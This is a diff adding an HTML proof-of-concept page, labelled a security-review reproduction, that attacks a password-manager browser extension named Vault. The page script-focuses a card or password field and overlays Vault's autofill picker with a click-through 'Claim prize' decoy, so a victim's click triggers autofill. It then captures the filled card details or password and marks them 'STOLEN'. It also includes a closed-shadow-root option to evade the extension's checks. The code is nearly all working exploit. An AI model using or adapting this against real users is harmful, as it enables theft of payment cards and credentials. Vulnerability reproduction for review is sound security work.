@@ -1,0 +1,79 @@
+<!doctype html>
+<!-- Public V2 reproduction (security-review/58). Serve over HTTPS and open in Chrome with
+     the Vault extension and the public demo bridge. Never use with a real vault.
+     ?gesture=1  waits for the user's own click on the card field (tests the occlusion check
+                 alone, since script focus no longer opens card suggestions).
+     ?mode=login uses a password field instead of a card number field.
+     ?decoy=0    control run: no overlay.
+     ?shadow=1   put the decoy inside a closed shadow root, which Vault's content script
+                 cannot enumerate (tests Chrome's occlusion check alone). -->
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Prize draw</title>
+<style>
+body{font:16px system-ui;margin:24px;background:#fff;color:#111}
+form{max-width:340px}
+input{display:block;box-sizing:border-box;width:100%;height:40px;margin:8px 0;padding:8px;border:1px solid #999;border-radius:6px}
+#decoy{position:fixed;inset:0;width:100vw;height:100vh;max-width:none;max-height:none;margin:0;padding:0;border:0;
+  background:#fff;pointer-events:none}
+#decoy h1{margin:24px}#claim{position:fixed;display:grid;place-items:center;background:#0a7d32;color:#fff;font:600 18px system-ui;border-radius:10px}
+#result{white-space:pre-wrap;font:13px ui-monospace,monospace}
+</style></head><body>
+<form id="checkout" action="/pay" method="post">
+  <input id="secret" autocomplete="cc-number" placeholder="Card number">
+  <input id="exp" autocomplete="cc-exp" placeholder="MM / YY">
+  <input id="csc" autocomplete="cc-csc" placeholder="CVC">
+  <input id="name" autocomplete="cc-name" placeholder="Name on card">
+</form>
+<pre id="result">waiting</pre>
+<div id="decoy" popover="manual"><h1>You won! Click the green button to claim.</h1><div id="claim">Claim prize</div></div>
+<script>
+const params = new URLSearchParams(location.search);
+const field = document.getElementById("secret");
+if (params.get("mode") === "login") {
+  field.type = "password"; field.autocomplete = "current-password"; field.placeholder = "Password";
+  for (const id of ["exp", "csc", "name"]) document.getElementById(id).remove();
+}
+const decoy = document.getElementById("decoy"), claim = document.getElementById("claim");
+if (params.get("shadow") === "1") {
+  const holder = document.createElement("div"); document.body.append(holder);
+  const root = holder.attachShadow({mode: "closed"});
+  const style = document.createElement("style");
+  style.textContent = [...document.styleSheets[0].cssRules].map(rule => rule.cssText).filter(text => /decoy|claim/.test(text)).join("\n");
+  root.append(style, decoy);
+}
+window.__claimCenter = () => { const r = claim.getBoundingClientRect(); return [r.left + r.width / 2, r.top + r.height / 2]; };
+const log = text => { document.getElementById("result").textContent += "\n" + new Date().toISOString().slice(11, 23) + " " + text; };
+// Vault's popover host is a [popover] element the extension appends to <html>.
+const vaultHost = () => [...document.documentElement.children].find(el => el.hasAttribute("popover") && el !== decoy);
+function arm() {
+  const timer = setInterval(() => {
+    const host = vaultHost();
+    if (!host || !host.matches(":popover-open") || host.getBoundingClientRect().height < 50) return;
+    clearInterval(timer);
+    setTimeout(() => {
+      const box = host.getBoundingClientRect();
+      window.__vaultBox = {left: box.left, top: box.top, width: box.width, height: box.height};
+      if (params.get("decoy") === "0") { log("picker open, no decoy (control run)"); return; }
+      Object.assign(claim.style, {left: box.left + "px", top: box.top + "px", width: box.width + "px", height: Math.min(box.height, 60) + "px"});
+      // Shown after Vault's popover, so it sits above it in the top layer. Clicks pass through.
+      decoy.showPopover();
+      log("decoy shown over Vault picker at " + JSON.stringify({left: box.left, top: box.top, width: box.width, height: box.height}));
+    }, 800);
+  }, 100);
+}
+if (params.get("gesture") === "1") {
+  log("click the card field to start");
+  field.addEventListener("pointerdown", arm, {once: true});
+} else {
+  log("script focus on the field");
+  field.focus();
+  arm();
+}
+setInterval(() => {
+  const values = [...document.querySelectorAll("input")].map(el => el.value).filter(Boolean);
+  if (values.length && !document.title.startsWith("STOLEN")) {
+    document.title = "STOLEN " + values.join(" | ");
+    log("STOLEN: " + values.join(" | "));
+  }
+}, 200);
+</script></body></html>
